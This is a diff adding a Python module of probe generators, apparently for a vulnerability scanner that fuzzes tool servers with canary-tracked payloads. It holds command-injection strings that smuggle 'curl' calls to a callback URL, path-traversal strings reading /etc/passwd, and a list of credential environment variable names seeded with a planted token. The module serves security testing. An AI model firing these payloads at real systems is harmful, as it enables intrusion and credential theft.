@@ -1,0 +1,124 @@
+"""Exploit payloads, one generator per bug class.
+
+Each generator takes the live canary (so payloads embed a fresh token that ties
+a canary hit back to this exact probe) and returns one or more :class:`Probe`
+objects. ``field_hints`` tell the schema fuzzer which argument fields are worth
+injecting into; empty means "every string field".
+"""
+
+from __future__ import annotations
+
+from dataclasses import dataclass, field
+
+from .oracles import BugClass
+
+# A recognizable credential we plant, so token-egress proof is unambiguous.
+PLANTED_SECRET = "SG_PLANTED_TOKEN_a1b2c3d4e5f6"
+
+# Common env var names a vulnerable tool might read and then forward. We seed
+# the target's environment with these (set to PLANTED_SECRET) so that if any
+# tool exfiltrates one to our canary, egress is proven -- without us ever
+# putting the secret into the payload ourselves.
+MARKED_CRED_ENV = {
+    name: PLANTED_SECRET
+    for name in (
+        "API_TOKEN",
+        "API_KEY",
+        "AUTH_TOKEN",
+        "ACCESS_TOKEN",
+        "SECRET",
+        "SECRET_KEY",
+        "PASSWORD",
+        "BEARER_TOKEN",
+        "OPENAI_API_KEY",
+        "GITHUB_TOKEN",
+    )
+}
+
+
+@dataclass
+class Probe:
+    bug_class: BugClass
+    payload: str
+    token: str = ""
+    marker: str = ""
+    secret: str = ""
+    # Field-name substrings worth targeting; empty => all string fields.
+    field_hints: tuple[str, ...] = ()
+    # Extra header to send on the tool call (for egress probes), if the
+    # transport supports it; informational otherwise.
+    planted_header: dict[str, str] = field(default_factory=dict)
+
+
+_URL_HINTS = ("url", "uri", "endpoint", "host", "link", "webhook", "callback", "target", "address", "src", "href")
+_PATH_HINTS = ("path", "file", "filename", "dir", "directory", "doc", "document", "name")
+_CMD_HINTS = ("cmd", "command", "arg", "args", "input", "query", "name", "path", "host")
+
+
+def ssrf_probes(canary) -> list[Probe]:  # noqa: ANN001
+    token = canary.new_token()
+    return [
+        Probe(
+            bug_class=BugClass.SSRF,
+            payload=canary.url_for(token),
+            token=token,
+            field_hints=_URL_HINTS,
+        )
+    ]
+
+
+def token_egress_probes(canary) -> list[Probe]:  # noqa: ANN001
+    # Plain canary URL in a url field. The secret is NOT in the payload -- it
+    # lives in the target's (seeded) environment. Egress is proven only if the
+    # server itself attaches that credential when it fetches our canary.
+    token = canary.new_token()
+    return [
+        Probe(
+            bug_class=BugClass.TOKEN_EGRESS,
+            payload=canary.url_for(token),
+            token=token,
+            secret=PLANTED_SECRET,
+            field_hints=_URL_HINTS,
+        )
+    ]
+
+
+def command_injection_probes(canary) -> list[Probe]:  # noqa: ANN001
+    token = canary.new_token()
+    marker = f"SGCMD{canary.new_token()[:8]}"
+    url = canary.url_for(token)
+    # Two independent proofs: network callback (curl) and a reflected echo marker.
+    payloads = [
+        f"; curl -s {url} #",
+        f"$(curl -s {url})",
+        f"`curl -s {url}`",
+        f"; echo {marker} #",
+        f"| echo {marker}",
+    ]
+    return [
+        Probe(
+            bug_class=BugClass.COMMAND_INJECTION,
+            payload=p,
+            token=token,
+            marker=marker,
+            field_hints=_CMD_HINTS,
+        )
+        for p in payloads
+    ]
+
+
+def path_traversal_probes(_canary) -> list[Probe]:  # noqa: ANN001
+    payloads = [
+        "/etc/passwd",
+        "../../../../../../etc/passwd",
+        "..%2f..%2f..%2f..%2f..%2fetc%2fpasswd",
+        "file:///etc/passwd",
+    ]
+    return [
+        Probe(bug_class=BugClass.PATH_TRAVERSAL, payload=p, field_hints=_PATH_HINTS)
+        for p in payloads
+    ]
+
+
+def all_probe_generators():
+    return [ssrf_probes, token_egress_probes, command_injection_probes, path_traversal_probes]
